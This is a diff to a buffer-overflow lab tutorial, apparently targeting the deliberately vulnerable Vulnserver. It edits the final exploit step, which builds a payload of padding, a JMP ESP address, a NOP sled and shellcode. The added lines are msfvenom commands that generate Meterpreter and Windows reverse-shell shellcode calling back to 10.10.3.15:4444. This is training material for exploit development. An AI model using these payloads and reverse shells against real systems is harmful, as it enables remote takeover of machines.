@@ -217,7 +217,7 @@ Goal: find a reliable `JMP ESP` address in `myvuln.dll` to redirect execution. [
 
 ### 6) Build and send the final exploit
 
-Goal: overwrite EIP with `JMP ESP`, then land into a NOP sled + shellcode. [file:7]
+Goal: overwrite EIP with `JMP ESP`, then land into a NOP sled + shellcode
 
 1. Open `exploit.py` and adjust:
 
@@ -228,6 +228,12 @@ Goal: overwrite EIP with `JMP ESP`, then land into a NOP sled + shellcode. [file
      ```python
      payload = b"A" * OFFSET + JMP_ESP + b"\x90" * NOP_COUNT + shellcode
      ```
+
+   - We can use following msfconsole framwork command to generate shellcode ( For Ethical Use Only )
+
+      + `msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.3.15 LPORT=4444 EXITFUNC=thread -e x86/alpha_mixed -f python -v shellcode`
+      + `msfvenom -p windows/shell_reverse_tcp LHOST=10.10.3.15 LPORT=4444 EXITFUNC=thread -e x86/alpha_mixed -f python -v shellcode`
+      + `msfvenom -p windows/exec CMD=calc.exe EXITFUNC=thread -e x86/alpha_mixed -f python -v shellcode`
 
 2. Restart `vulnserver.exe` under Immunity, press `F9`.
 3. On the attacker : `python3 exploit.py`
